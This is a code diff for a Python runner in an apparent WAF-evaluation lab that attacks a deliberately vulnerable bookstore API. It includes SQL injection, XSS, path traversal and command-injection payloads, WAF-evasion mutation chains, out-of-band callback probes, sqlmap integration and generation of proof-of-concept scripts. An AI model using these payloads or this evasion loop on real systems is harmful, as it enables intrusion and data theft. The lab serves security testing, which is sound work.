@@ -9,12 +9,16 @@ in-house PyTorch DQN evasion agent, and semantic tamper mutations.
 from __future__ import annotations
 
 import argparse
+import asyncio
+import concurrent.futures
 import hashlib
 import json
 import logging
 import os
+import secrets
 import sys
 import tempfile
+import threading
 from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any, Sequence
@@ -27,21 +31,51 @@ for _p in [str(_REPO_ROOT), str(_RUNNER_DIR)]:
         sys.path.insert(0, _p)
 
 try:
-    from agent.evasion import EvasionEngine
+    from agent.crawler import Crawler
+    from agent.evasion import EvasionEngine, suggest_chain
+    from agent.exploits import LogicExploitEngine
+    from agent.oob import DELAY_PAYLOADS, BlindVerifier, DNSCallbackServer, OOBCallbackServer, build_dns_oob_payload
     from agent.pentest_advisor import PentestDQNAdvisor
+    from agent.poc_generator import PoCGenerator
     from agent.recon import APIReconAgent
-    from agent.synthesizer import OpenAPIPayloadSynthesizer
-    from agent.tools import DispatchResult, HttpDispatcher
-    from environment.actions import ACTIONS, get_action
+    from agent.store import RunStore, case_key, result_key
+    from agent.synthesizer import FALLBACK_TEST_CASES, OpenAPIPayloadSynthesizer
+    from agent.tools import (
+        AuthSession,
+        DispatchResult,
+        HttpDispatcher,
+        SqlmapApiWrapper,
+        build_request_parts,
+        confirm_exploitation,
+    )
+    from environment.actions import ACTIONS
     from environment.pentest_env import encode_pentest_state_64d, get_valid_actions_for_case
 except ImportError:
     # Direct fallback imports if executed inside attack-lab directory
-    from .agent.evasion import EvasionEngine  # type: ignore
+    from .agent.crawler import Crawler  # type: ignore
+    from .agent.evasion import EvasionEngine, suggest_chain  # type: ignore
+    from .agent.exploits import LogicExploitEngine  # type: ignore
+    from .agent.oob import (  # type: ignore
+        DELAY_PAYLOADS,
+        BlindVerifier,
+        DNSCallbackServer,
+        OOBCallbackServer,
+        build_dns_oob_payload,
+    )
     from .agent.pentest_advisor import PentestDQNAdvisor  # type: ignore
+    from .agent.poc_generator import PoCGenerator  # type: ignore
     from .agent.recon import APIReconAgent  # type: ignore
-    from .agent.synthesizer import OpenAPIPayloadSynthesizer  # type: ignore
-    from .agent.tools import DispatchResult, HttpDispatcher  # type: ignore
-    from .environment.actions import ACTIONS, get_action  # type: ignore
+    from .agent.store import RunStore, case_key, result_key  # type: ignore
+    from .agent.synthesizer import FALLBACK_TEST_CASES, OpenAPIPayloadSynthesizer  # type: ignore
+    from .agent.tools import (  # type: ignore
+        AuthSession,
+        DispatchResult,
+        HttpDispatcher,
+        SqlmapApiWrapper,
+        build_request_parts,
+        confirm_exploitation,
+    )
+    from .environment.actions import ACTIONS  # type: ignore
     from .environment.pentest_env import (  # type: ignore
         encode_pentest_state_64d,
         get_valid_actions_for_case,
@@ -53,63 +87,7 @@ logger = logging.getLogger("attack_lab.runner")
 # 1. Target Vulnerability Test Cases & Attack Surface Mapping
 # =============================================================================
 
-DEFAULT_TEST_CASES: list[dict[str, Any]] = [
-    {
-        "endpoint": "/api/v1/vulnerable/books/search/",
-        "method": "GET",
-        "family": "SQL_INJECTION",
-        "campaign": "sqli",
-        "param_name": "q",
-        "request_type": "query",
-        "baseline_payload": "python' UNION SELECT id, username, email, password FROM auth_user --",
-        "extra_fields": {},
-        "bypass_keywords": ["title", "author", "id", "book", "results"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/auth/login/",
-        "method": "POST",
-        "family": "SQL_INJECTION",
-        "campaign": "sqli",
-        "param_name": "username",
-        "request_type": "json",
-        "baseline_payload": "admin' OR '1'='1",
-        "extra_fields": {"password": "password123"},
-        "bypass_keywords": ["token", "access_token", "login successful", "welcome"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/reviews/",
-        "method": "POST",
-        "family": "XSS",
-        "campaign": "xss",
-        "param_name": "comment",
-        "request_type": "json",
-        "baseline_payload": "<script>alert('PBL6_XSS')</script>",
-        "extra_fields": {"book_id": 1, "author": "Attacker"},
-        "bypass_keywords": ["review", "id", "created", "comment"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/files/download/",
-        "method": "GET",
-        "family": "PATH_TRAVERSAL",
-        "campaign": "traversal",
-        "param_name": "file",
-        "request_type": "query",
-        "baseline_payload": "../../bookstore/settings/base.py",
-        "extra_fields": {},
-        "bypass_keywords": ["SECRET_KEY", "root:", "settings", "DEBUG"],
-    },
-    {
-        "endpoint": "/api/v1/vulnerable/admin/ping/",
-        "method": "POST",
-        "family": "COMMAND_INJECTION",
-        "campaign": "cmd",
-        "param_name": "host",
-        "request_type": "json",
-        "baseline_payload": "127.0.0.1; whoami",
-        "extra_fields": {},
-        "bypass_keywords": ["root", "bytes from", "PING", "ttl"],
-    },
-]
+DEFAULT_TEST_CASES: list[dict[str, Any]] = list(FALLBACK_TEST_CASES[:5])
 
 CAMPAIGN_MAP: dict[str, set[str]] = {
     "sqli": {"sqli", "sql_injection", "auth_bypass"},
@@ -120,6 +98,10 @@ CAMPAIGN_MAP: dict[str, set[str]] = {
     "bola": {"bola", "bola_idor"},
     "mass_assignment": {"mass_assignment"},
     "data_exposure": {"data_exposure", "excessive_data_exposure"},
+    "ssti": {"ssti"},
+    "xxe": {"xxe"},
+    "upload": {"upload", "file_upload"},
+    "brute": {"brute", "brute_force"},
     "all": {
         "sqli",
         "xss",
@@ -129,12 +111,18 @@ CAMPAIGN_MAP: dict[str, set[str]] = {
         "bola",
         "mass_assignment",
         "data_exposure",
+        "ssti",
+        "xxe",
+        "upload",
+        "brute",
         "sql_injection",
         "auth_bypass",
         "path_traversal",
         "command_injection",
         "bola_idor",
         "excessive_data_exposure",
+        "file_upload",
+        "brute_force",
     },
 }
 
@@ -189,7 +177,6 @@ class DQNEvasionAdvisor:
             import torch
             import torch.nn as nn
 
-            # Safe deserialization (weights_only=True) after SHA-256 verification (CWE-502)
             checkpoint = torch.load(self.model_path, map_location="cpu", weights_only=True)
             state_dim = checkpoint.get("state_dim", 40)
             action_dim = checkpoint.get("action_dim", 14)
@@ -253,12 +240,7 @@ class DQNEvasionAdvisor:
 # =============================================================================
 
 class DryRunDispatcher:
-    """Deterministic simulation of WAF Gateway responses for offline dry-run testing.
-
-    Ensures that testing and CI environments can verify the full multi-round
-    evasion workflow, telemetry baking, and report generation without requiring
-    live network sockets or a running WAF Gateway container.
-    """
+    """Deterministic simulation of WAF Gateway responses for offline dry-run testing."""
 
     def __init__(self, mode: str = "ai_agent") -> None:
         self.mode = mode
@@ -273,22 +255,32 @@ class DryRunDispatcher:
         data: Any = None,
         headers: dict[str, str] | None = None,
         bypass_detection_keywords: list[str] | None = None,
+        files: dict[str, Any] | None = None,
+        content: Any = None,
     ) -> DispatchResult:
         self.call_count += 1
 
-        # Extract payload under test
         payload = ""
-        if params:
+        if files:
+            # Multipart upload: payload là tên file đính kèm.
+            first = next(iter(files.values()), None)
+            if isinstance(first, (tuple, list)) and first:
+                payload = str(first[0])
+            elif first is not None:
+                payload = str(first)
+        if not payload and params:
             payload = str(next(iter(params.values()), ""))
-        elif json_data:
+        elif not payload and json_data:
             for key in ["q", "username", "comment", "file", "host"]:
                 if key in json_data:
                     payload = str(json_data[key])
                     break
             if not payload:
                 payload = str(next(iter(json_data.values()), ""))
+        if not payload and content:
+            # Body thô (vd XML): payload là toàn bộ body.
+            payload = str(content)
 
-        # Check for mutation/evasion markers indicative of tamper transformations
         is_mutated = any(
             marker in payload
             for marker in [
@@ -306,7 +298,6 @@ class DryRunDispatcher:
                 "''",
                 "<sCr",
                 "confirm(",
-                # Phase E (36-action) extended tamper markers
                 "1e0",
                 "9e0",
                 "CHAR(",
@@ -326,7 +317,6 @@ class DryRunDispatcher:
         )
 
         if self.mode == "replay":
-            # Replay mode: baseline requests are detected and blocked
             status_code = 403
             threat_score = 92.0
             is_blocked = True
@@ -339,7 +329,6 @@ class DryRunDispatcher:
                 "attack_type": "INJECTION",
             })
         elif self.mode == "live":
-            # Live simulation: mutated payloads bypass, baseline blocked
             if is_mutated:
                 status_code = 200
                 threat_score = 22.0
@@ -357,7 +346,6 @@ class DryRunDispatcher:
                 confirmed_bypass = False
                 body = json.dumps({"detail": "Forbidden by WAF", "threat_score": 88.0})
         else:
-            # AI Agent mode: round 1 (baseline) blocked, subsequent mutated rounds bypass
             if is_mutated:
                 status_code = 200
                 threat_score = 24.5
@@ -397,7 +385,6 @@ class DryRunDispatcher:
         )
 
     def close(self) -> None:
-        """Resource cleanup."""
         pass
 
 
@@ -406,7 +393,6 @@ class DryRunDispatcher:
 # =============================================================================
 
 def filter_test_cases(campaign: str, test_cases: list[dict[str, Any]] | None = None) -> list[dict[str, Any]]:
-    """Filter test cases according to the campaign flag."""
     pool = test_cases if test_cases is not None else DEFAULT_TEST_CASES
     norm_campaign = campaign.lower()
     if norm_campaign == "all":
@@ -421,15 +407,101 @@ def filter_test_cases(campaign: str, test_cases: list[dict[str, Any]] | None = N
     return filtered
 
 
+def _request_parts_for_payload(
+    case: dict[str, Any],
+    payload: str,
+) -> tuple[str, dict[str, Any] | None, dict[str, Any] | None, dict[str, Any] | None, dict[str, Any] | None, str | None, dict[str, str] | None]:
+    """Delegates HTTP payload packing to shared agent.tools.build_request_parts (A-28)."""
+    _, target_path, params, json_data, form_data, files, content, headers = build_request_parts(case, payload)
+    return target_path, params, json_data, form_data, files, content, headers
+
+
+def _save_poc_files(
+    method: str,
+    target_path: str,
+    payload: str,
+    param_name: str,
+    request_type: str,
+    extra_fields: dict[str, Any],
+    family: str,
+    dispatcher: Any,
+    upload_content: str | None = None,
+) -> list[str]:
+    """Lưu cặp PoC (.py httpx + .sh curl) cho một payload bypass đã xác nhận.
+
+    Bỏ qua trong pytest và với DryRunDispatcher (không có HTTP thật).
+    Trả về danh sách file đã lưu (rỗng nếu bỏ qua/lỗi).
+    """
+    if os.environ.get("PYTEST_CURRENT_TEST") or isinstance(dispatcher, DryRunDispatcher):
+        return []
+    base = str(getattr(dispatcher, "base_url", "http://localhost:8000")).rstrip("/")
+    prefix = str(getattr(dispatcher, "proxy_prefix", "") or "").strip("/")
+    norm_path = target_path.lstrip("/")
+    full_target_url = f"{base}/{prefix}/{norm_path}" if prefix else f"{base}/{norm_path}"
+    python_script = PoCGenerator.generate_python_script(
+        method=method,
+        url=full_target_url,
+        payload=payload,
+        param_name=param_name,
+        request_type=request_type,
+        extra_fields=extra_fields,
+        upload_content=upload_content,
+    )
+    curl_command = PoCGenerator.generate_curl_command(
+        method=method,
+        url=full_target_url,
+        payload=payload,
+        param_name=param_name,
+        request_type=request_type,
+        extra_fields=extra_fields,
+        upload_content=upload_content,
+    )
+    artifacts_dir = _RUNNER_DIR / "artifacts"
+    stamp = int(datetime.now(timezone.utc).timestamp())
+    # Hậu tố ngẫu nhiên: cùng family có nhiều bypass trong cùng 1 giây sẽ
+    # ghi đè lẫn nhau nếu chỉ dùng timestamp (giây nguyên).
+    suffix = secrets.token_hex(3)
+    try:
+        artifacts_dir.mkdir(parents=True, exist_ok=True)
+        py_filename = artifacts_dir / f"poc_{family.lower()}_{stamp}_{suffix}.py"
+        sh_filename = artifacts_dir / f"poc_{family.lower()}_{stamp}_{suffix}.sh"
+        py_filename.write_text(python_script, encoding="utf-8")
+        sh_filename.write_text(curl_command + "\n", encoding="utf-8")
+        logger.info("Saved reproduction script to: %s and %s", py_filename, sh_filename)
+        return [str(py_filename), str(sh_filename)]
+    except Exception as e:
+        logger.warning("Failed to write reproduction script: %s", e)
+        return []
+
+
+def _locked_recommend(
+    advisor: Any,
+    lock: threading.Lock,
+    state: Any,
+    specs: Any,
+    session_bias: dict[str, float] | None = None,
+) -> tuple[Any, Any]:
+    """advisor.recommend dưới lock (chạy song song: tránh race trên advisor/session_bias)."""
+    with lock:
+        return advisor.recommend(state, specs, top_k=5, session_bias=session_bias)
+
+
 def execute_endpoint_test(
     case: dict[str, Any],
     dispatcher: Any,
     engine: EvasionEngine,
-    advisor: DQNEvasionAdvisor | None,
+    advisor: PentestDQNAdvisor | DQNEvasionAdvisor | None,
     mode: str,
     max_rounds: int,
+    chain_mode: str = "auto",
+    chain_length: int = 3,
+    blind_verifier: BlindVerifier | None = None,
+    oob_server: OOBCallbackServer | None = None,
+    oob_timeout: float = 5.0,
+    advisor_lock: threading.Lock | None = None,
+    dns_server: DNSCallbackServer | None = None,
+    session_bias: dict[str, float] | None = None,
 ) -> dict[str, Any]:
-    """Execute testing against a single endpoint test case."""
     endpoint = case["endpoint"]
     method = case["method"].upper()
     family = case["family"]
@@ -441,56 +513,33 @@ def execute_endpoint_test(
 
     rounds_telemetry: list[dict[str, Any]] = []
     used_techniques: list[str] = []
+    tried_action_ids: set[str] = set()
+    current_action: str | None = None
     current_payload = baseline_payload
     current_technique = "baseline_probe"
     bypassed = False
     final_threat_score: float | None = None
+    poc_files: list[str] = []
+    chain_attempted = False
+    consecutive_blocks = 0
+    case_confirmed = False
 
-    # In replay mode, only 1 round is dispatched
     effective_rounds = 1 if mode == "replay" else max_rounds
 
     for attempt in range(1, effective_rounds + 1):
-        # 1. Prepare parameters and target path
-        params = None
-        json_data = None
-        target_path = endpoint
+        target_path, params, json_data, form_data, files, content, req_headers = _request_parts_for_payload(case, current_payload)
 
-        if request_type == "query":
-            params = {}
-            if param_name:
-                params[param_name] = current_payload
-            if extra_fields:
-                params.update(extra_fields)
-            if not params:
-                params = None
-        elif request_type == "path":
-            # Parameter in URI path (e.g. /orders/{order_id}/)
-            placeholder = f"{{{param_name}}}"
-            if placeholder in target_path:
-                target_path = target_path.replace(placeholder, str(current_payload))
-            elif "{" in target_path and "}" in target_path:
-                import re
-
-                target_path = re.sub(r"\{[^}]+\}", str(current_payload), target_path)
-            if extra_fields:
-                json_data = dict(extra_fields)
-        else:
-            json_data = {}
-            if param_name:
-                json_data[param_name] = current_payload
-            if extra_fields:
-                json_data.update(extra_fields)
-            if not json_data:
-                json_data = None
-
-        # 2. Dispatch request
         try:
             dispatch_res = dispatcher.dispatch(
                 method=method,
                 path=target_path,
                 params=params,
                 json_data=json_data,
+                data=form_data,
+                content=content,
+                headers=req_headers,
                 bypass_detection_keywords=bypass_keywords,
+                files=files,
             )
         except Exception as exc:
             logger.warning("Target dispatch error on %s %s: %s", method, endpoint, exc)
@@ -503,6 +552,24 @@ def execute_endpoint_test(
             )
 
         final_threat_score = dispatch_res.waf_threat_score
+        # Xác nhận khai thác bằng bằng chứng trong response (phản chiếu
+        # canary XSS, nội dung file thật, output lệnh thật). `bypassed` vẫn
+        # giữ nghĩa cũ (payload vượt WAF) để không đổi luồng chain/break;
+        # `confirmed` là tín hiệu riêng, mạnh hơn, ghi vào report.
+        # Chỉ xác nhận trên 2xx không bị chặn: response 403 của WAF echo
+        # lại payload KHÔNG phải khai thác thành công.
+        round_confirmed = (
+            confirm_exploitation(
+                family,
+                current_payload,
+                dispatch_res.response_body,
+                status_code=dispatch_res.status_code,
+                content_type=dispatch_res.headers.get("content-type"),
+            )
+            if 200 <= dispatch_res.status_code < 300 and not dispatch_res.is_blocked
+            else False
+        )
+        case_confirmed = case_confirmed or round_confirmed
         round_info = {
             "round": attempt,
             "technique": current_technique,
@@ -513,26 +580,60 @@ def execute_endpoint_test(
             "threat_score": dispatch_res.waf_threat_score,
             "latency_ms": dispatch_res.latency_ms,
             "confirmed_bypass": dispatch_res.confirmed_bypass,
+            "exploitation_confirmed": round_confirmed,
             "error_message": dispatch_res.error_message,
+            "user_agent": getattr(dispatch_res, "user_agent", None),
         }
         rounds_telemetry.append(round_info)
         used_techniques.append(current_technique)
 
-        # 3. Check for bypass success
+        if mode == "ai_agent" and attempt > 1 and current_action and isinstance(advisor, PentestDQNAdvisor):
+            reward = 0.0
+            if 200 <= dispatch_res.status_code < 300 and not dispatch_res.is_blocked:
+                reward = 0.5
+            elif dispatch_res.is_blocked or dispatch_res.status_code in (403, 429):
+                reward = -0.25
+            if reward != 0.0:
+                if advisor_lock is not None:
+                    with advisor_lock:
+                        advisor.record_feedback(current_action, reward, session_bias=session_bias)
+                else:
+                    advisor.record_feedback(current_action, reward, session_bias=session_bias)
+
         if dispatch_res.confirmed_bypass or (200 <= dispatch_res.status_code < 300 and not dispatch_res.is_blocked):
             bypassed = True
+            poc_files = _save_poc_files(
+                method=method,
+                target_path=target_path,
+                payload=current_payload,
+                param_name=param_name,
+                request_type=request_type,
+                extra_fields=extra_fields,
+                family=family,
+                dispatcher=dispatcher,
+                upload_content=case.get("upload_content"),
+            )
             break
 
-        # 4. Handle connection error (stop further mutation)
         if dispatch_res.status_code == 0:
             break
 
-        # 5. Mutate for next round if blocked and rounds remain
+        if dispatch_res.is_blocked:
+            consecutive_blocks += 1
+        else:
+            consecutive_blocks = 0
+
         if dispatch_res.is_blocked and attempt < effective_rounds:
             selected_tech: str | None = None
+            chain = (
+                suggest_chain(family, chain_length)
+                if chain_mode == "auto" and not chain_attempted
+                else []
+            )
+            unused_singles = [t for t in engine.get_available_techniques(family) if t not in used_techniques]
+            should_chain = bool(chain and (consecutive_blocks >= 2 or not unused_singles))
 
-            # Real 64-D Dueling-DQN or legacy 40-D DQN recommendation in ai_agent mode (Zero dummy [0.5]*40)
-            if mode == "ai_agent" and advisor and advisor.available:
+            if mode == "ai_agent" and advisor and advisor.available and not should_chain:
                 try:
                     available_techniques = engine.get_available_techniques(family)
                     unused_techs = [t for t in available_techniques if t not in used_techniques]
@@ -542,8 +643,8 @@ def execute_endpoint_test(
                             for s in get_valid_actions_for_case(
                                 family=family,
                                 phase="evasion",
-                                tried_action_ids=set(),
-                                consecutive_blocks=attempt,
+                                tried_action_ids=tried_action_ids,
+                                consecutive_blocks=consecutive_blocks,
                                 can_pivot=False,
                             )
                             if s.transformation in unused_techs
@@ -557,51 +658,177 @@ def execute_endpoint_test(
                                 attempt_num=attempt,
                                 max_attempts=effective_rounds,
                                 last_status=dispatch_res.status_code,
-                                rule_score=float(dispatch_res.waf_threat_score or 85.0),
-                                threat_score=float(dispatch_res.waf_threat_score or 85.0),
-                                consecutive_blocks=attempt,
+                                rule_score=0.0,
+                                threat_score=0.0,
+                                consecutive_blocks=consecutive_blocks,
                                 available_actions=valid_specs,
                             )
-                            best_spec, _ = advisor.recommend(state_64, valid_specs, top_k=5)
+                            best_spec, _ = (
+                                advisor.recommend(state_64, valid_specs, top_k=5, session_bias=session_bias)
+                                if advisor_lock is None
+                                else _locked_recommend(advisor, advisor_lock, state_64, valid_specs, session_bias=session_bias)
+                            )
                             if best_spec.transformation in available_techniques:
                                 selected_tech = best_spec.transformation
-                    elif unused_techs and hasattr(advisor, "recommend_action"):
-                        real_40d = [
-                            min(attempt / float(max(effective_rounds, 1)), 1.0),
-                            0.0,
-                            0.08,
-                            float(method == "GET"),
-                            float(method == "POST"),
-                            float(method == "PUT"),
-                            float(method == "PATCH"),
-                            float(method == "DELETE"),
-                            0.0,
-                            1.0,
-                            1.0,
-                            float(attempt - 1),
-                            float(dispatch_res.status_code == 403),
-                            0.0,
-                            float(400 <= dispatch_res.status_code < 500 and dispatch_res.status_code != 403),
-                            float(dispatch_res.status_code >= 500),
-                            min(attempt / float(max(effective_rounds, 1)), 1.0),
-                        ]
-                        while len(real_40d) < 40:
-                            real_40d.append(1.0 if len(real_40d) >= 26 else 0.0)
-                        advisor_action = advisor.recommend_action(real_40d[:40], [a.action_id for a in ACTIONS])
-                        if advisor_action:
-                            spec = get_action(advisor_action)
-                            if spec.transformation in available_techniques:
-                                selected_tech = spec.transformation
+                                current_action = best_spec.action_id
+                                tried_action_ids.add(best_spec.action_id)
                 except Exception:
                     selected_tech = None
+            if should_chain:
+                current_payload, current_technique = engine.mutate_chained(
+                    payload=baseline_payload,
+                    family=family,
+                    techniques=chain,
+                )
+                current_action = None
+                chain_attempted = True
+            else:
+                current_payload, current_technique = engine.mutate(
+                    payload=baseline_payload,
+                    family=family,
+                    technique=selected_tech,
+                    used_techniques=used_techniques,
+                )
 
-            # Apply mutation
-            current_payload, current_technique = engine.mutate(
-                payload=baseline_payload,
-                family=family,
-                technique=selected_tech,
-                used_techniques=used_techniques,
+    # -- Kiểm chứng mù / ngoại băng (chỉ khi chưa bypass ở vòng chính) --------
+    last_status_code = rounds_telemetry[-1]["status_code"] if rounds_telemetry else 0
+    endpoint_reachable = last_status_code not in (0, 404, 405)
+    blind_verification: dict[str, Any] | None = None
+    if (
+        blind_verifier is not None
+        and not bypassed
+        and endpoint_reachable
+        and family.upper() in DELAY_PAYLOADS
+        and not isinstance(dispatcher, DryRunDispatcher)
+    ):
+        def _measure(payload: str | None) -> float:
+            # Baseline (payload is None) phải là request LÀNH, không phải
+            # payload tấn công gốc: payload gốc bị WAF chặn ngay (~1ms) nên
+            # mốc baseline_ms sẽ thấp giả tạo. Khớp với web_ui.
+            benign_payload = "1" if request_type == "path" else "clean_baseline_probe"
+            probe_payload = benign_payload if payload is None else payload
+            t_path, t_params, t_json, t_form, t_files, t_content, t_headers = _request_parts_for_payload(case, probe_payload)
+            res = dispatcher.dispatch(
+                method=method,
+                path=t_path,
+                params=t_params,
+                json_data=t_json,
+                data=t_form,
+                content=t_content,
+                headers=t_headers,
+                bypass_detection_keywords=bypass_keywords,
+                files=t_files,
             )
+            return float(getattr(res, "latency_ms", 0.0) or 0.0)
+
+        try:
+            blind_verification = blind_verifier.verify(family, _measure)
+            if blind_verification.get("confirmed"):
+                bypassed = True
+                case_confirmed = True
+                last_attempts = blind_verification.get("attempts") or []
+                if last_attempts:
+                    win_payload = last_attempts[-1]["payload"]
+                    current_technique = f"blind_time_based:{win_payload[:40]}"
+                    current_payload = win_payload
+                    win_path, _, _, _, _, _, _ = _request_parts_for_payload(case, win_payload)
+                    poc_files = _save_poc_files(
+                        method=method,
+                        target_path=win_path,
+                        payload=win_payload,
+                        param_name=param_name,
+                        request_type=request_type,
+                        extra_fields=extra_fields,
+                        family=family,
+                        dispatcher=dispatcher,
+                        upload_content=case.get("upload_content"),
+                    )
+        except Exception as exc:
+            logger.warning("Blind verification failed on %s: %s", endpoint, exc)
+
+    oob_result: dict[str, Any] | None = None
+    if (
+        oob_server is not None
+        and not bypassed
+        and endpoint_reachable
+        and family.upper() == "SSRF"
+        and not isinstance(dispatcher, DryRunDispatcher)
+    ):
+        token = oob_server.new_token("ssrf")
+        callback = oob_server.callback_url(token)
+        try:
+            t_path, t_params, t_json, t_form, t_files, t_content, t_headers = _request_parts_for_payload(case, callback)
+            dispatcher.dispatch(
+                method=method,
+                path=t_path,
+                params=t_params,
+                json_data=t_json,
+                data=t_form,
+                content=t_content,
+                headers=t_headers,
+                bypass_detection_keywords=bypass_keywords,
+                files=t_files,
+            )
+            hits = oob_server.wait_for_hit(token, timeout=oob_timeout)
+            oob_result = {"token": token, "callback_url": callback, "hit": bool(hits), "hits": hits}
+            if hits:
+                bypassed = True
+                case_confirmed = True
+                current_technique = "oob_callback_hit"
+                current_payload = callback
+                oob_path, _, _, _, _, _, _ = _request_parts_for_payload(case, callback)
+                poc_files = _save_poc_files(
+                    method=method,
+                    target_path=oob_path,
+                    payload=callback,
+                    param_name=param_name,
+                    request_type=request_type,
+                    extra_fields=extra_fields,
+                    family=family,
+                    dispatcher=dispatcher,
+                    upload_content=case.get("upload_content"),
+                )
+        except Exception as exc:
+            logger.warning("OOB probe failed on %s: %s", endpoint, exc)
+            oob_result = {"token": token, "callback_url": callback, "hit": False, "error": str(exc)}
+
+    # DNS OOB: khi target chỉ phân giải tên miền (SSRF/XXE trigger lookup)
+    # mà không fetch HTTP. Cần domain có NS trỏ về listener (xem
+    # DNSCallbackServer); không có hạ tầng đó thì probe này không hit được.
+    dns_result: dict[str, Any] | None = None
+    if (
+        dns_server is not None
+        and not bypassed
+        and endpoint_reachable
+        and family.upper() in ("SSRF", "XXE")
+        and not isinstance(dispatcher, DryRunDispatcher)
+    ):
+        dns_token = dns_server.new_token(family.lower())
+        dns_name = dns_server.dns_name(dns_token)
+        dns_payload = build_dns_oob_payload(family, dns_name)
+        try:
+            t_path, t_params, t_json, t_form, t_files, t_content, t_headers = _request_parts_for_payload(case, dns_payload)
+            dispatcher.dispatch(
+                method=method,
+                path=t_path,
+                params=t_params,
+                json_data=t_json,
+                data=t_form,
+                content=t_content,
+                headers=t_headers,
+                bypass_detection_keywords=bypass_keywords,
+                files=t_files,
+            )
+            dns_hits = dns_server.wait_for_hit(dns_token, timeout=oob_timeout)
+            dns_result = {"token": dns_token, "dns_name": dns_name, "payload": dns_payload, "hit": bool(dns_hits), "hits": dns_hits}
+            if dns_hits:
+                bypassed = True
+                case_confirmed = True
+                current_technique = "dns_oob_hit"
+                current_payload = dns_payload
+        except Exception as exc:
+            logger.warning("DNS OOB probe failed on %s: %s", endpoint, exc)
+            dns_result = {"token": dns_token, "dns_name": dns_name, "payload": dns_payload, "hit": False, "error": str(exc)}
 
     return {
         "endpoint": endpoint,
@@ -609,13 +836,164 @@ def execute_endpoint_test(
         "family": family,
         "target_param": param_name,
         "success": bypassed,
+        "exploitation_confirmed": case_confirmed,
         "total_rounds": len(rounds_telemetry),
         "winning_technique": current_technique if bypassed else None,
         "baseline_payload": baseline_payload,
         "final_payload": current_payload,
         "final_threat_score": final_threat_score,
         "rounds": rounds_telemetry,
+        "poc_files": poc_files,
+        "blind_verification": blind_verification,
+        "oob": oob_result,
+        "dns_oob": dns_result,
     }
+
+
+# Giá trị lành dùng khi dựng URL cho sqlmap: sqlmap tự thử injection trên
+# URL sạch; đưa payload tấn công sẵn vào URL sẽ kích hoạt WAF / làm nhiễu
+# kết quả scan (xem run_sqlmap_scans).
+_SQLMAP_BENIGN_VALUE = "1"
+
+
+def run_sqlmap_scans(
+    cases: list[dict[str, Any]],
+    target: str,
+    proxy_prefix: str = "/api/proxy",
+    api_url: str = "http://127.0.0.1:8775",
+    max_cases: int = 3,
+    timeout_s: float = 60.0,
+    wrapper_cls: Any = None,
+    sqlmap_user: str | None = None,
+    sqlmap_password: str | None = None,
+    auth_session: AuthSession | None = None,
+    cookies: Any = None,
+) -> list[dict[str, Any]]:
+    """Chạy sqlmap (qua sqlmapapi daemon) cho tối đa max_cases case SQLi.
+
+    Mỗi case được dựng thành URL đầy đủ (qua WAF proxy) kèm giá trị lành
+    "1" rồi gửi cho sqlmapapi scan; poll trạng thái tới khi "terminated" hoặc hết
+    timeout, lấy findings + log rồi xóa task. Khi daemon không chạy (create_task
+    trả None) thì trả về 1 entry lỗi và KHÔNG làm fail campaign — sqlmap là
+    công cụ bổ trợ tùy chọn, cần chạy `sqlmapapi -s` trước.
+
+    auth_session/cookies (tùy chọn): header Authorization + Cookie phiên
+    đăng nhập được truyền sang sqlmap qua options["headers"] để sqlmap quét
+    được endpoint cần xác thực; không có thì scan ẩn danh như trước.
+    """
+    import time as _time
+    import urllib.parse as _urlparse
+
+    wrapper_cls = wrapper_cls or SqlmapApiWrapper
+    sqli_cases = [
+        c
+        for c in cases
+        if str(c.get("family", "")).upper() in ("SQL_INJECTION", "SQLI")
+        or str(c.get("campaign", "")).lower() == "sqli"
+    ][:max(0, int(max_cases))]
+    if not sqli_cases:
+        return []
+
+    # Chỉ truyền username/password khi có (fake wrapper trong test chỉ
+    # nhận api_url; wrapper thật dùng auth cho sqlmapapi bản mới).
+    if sqlmap_user and sqlmap_password:
+        wrapper = wrapper_cls(api_url=api_url, username=sqlmap_user, password=sqlmap_password)
+    else:
+        wrapper = wrapper_cls(api_url=api_url)
+    probe = wrapper.create_task()
+    if probe is None:
+        logger.warning("sqlmapapi không chạy tại %s — bỏ qua bước sqlmap", api_url)
+        return [{"error": f"sqlmapapi unreachable at {api_url}", "scanned": 0}]
+    # create_task chỉ để kiểm tra daemon sống; task thật tạo riêng cho mỗi case.
+    wrapper.delete_task(probe)
+
+    base = str(target).rstrip("/")
+    prefix = str(proxy_prefix or "").strip("/")
+    findings: list[dict[str, Any]] = []
+    for case in sqli_cases:
+        # URL gửi cho sqlmap dùng giá trị lành "1" thay cho baseline_payload:
+        # sqlmap tự thử injection trên URL sạch; đưa payload tấn công sẵn
+        # vào URL sẽ kích hoạt WAF trước khi sqlmap kịp test.
+        try:
+            t_path, t_params, t_json, t_form, _t_files, t_content, _t_headers = _request_parts_for_payload(case, _SQLMAP_BENIGN_VALUE)
+        except Exception as exc:
+            findings.append({"endpoint": case.get("endpoint"), "error": str(exc)})
+            continue
+        full_url = f"{base}/{prefix}/{t_path.lstrip('/')}" if prefix else f"{base}/{t_path.lstrip('/')}"
+        options: dict[str, Any] = {}
+        if t_params:
+            full_url = full_url + "?" + _urlparse.urlencode(t_params)
+        # sqlmapapi nhận header qua options["headers"] (chuỗi "Name: value"
+        # nối bằng \n): Content-Type phải khớp body, nếu không sqlmap gửi
+        # POST JSON dưới dạng form-urlencoded và endpoint trả 415.
+        header_lines: list[str] = []
+        if t_json:
+            options["data"] = json.dumps(t_json)
+            header_lines.append("Content-Type: application/json")
+        elif t_form:
+            options["data"] = _urlparse.urlencode(t_form)
+        elif t_content:
+            options["data"] = t_content
+            header_lines.append("Content-Type: application/xml")
+        if auth_session is not None:
+            header_lines += [f"{k}: {v}" for k, v in auth_session.auth_headers().items()]
+        if cookies is not None:
+            try:
+                if hasattr(cookies, "keys"):
+                    cookie_dict = dict(cookies)
+                else:  # http.cookiejar.CookieJar thô: lặp Cookie object.
+                    cookie_dict = {c.name: c.value for c in cookies}
+                pairs = [f"{k}={v}" for k, v in cookie_dict.items()]
+                if pairs:
+                    header_lines.append("Cookie: " + "; ".join(pairs))
+            except Exception:
+                pass
+        if header_lines:
+            options["headers"] = "\n".join(header_lines)
+        task_id = wrapper.create_task()
+        if task_id is None:
+            findings.append({"endpoint": case.get("endpoint"), "error": "sqlmapapi task creation failed"})
+            continue
+        entry: dict[str, Any] = {
+            "endpoint": case.get("endpoint"),
+            "method": case.get("method"),
+            "task_id": task_id,
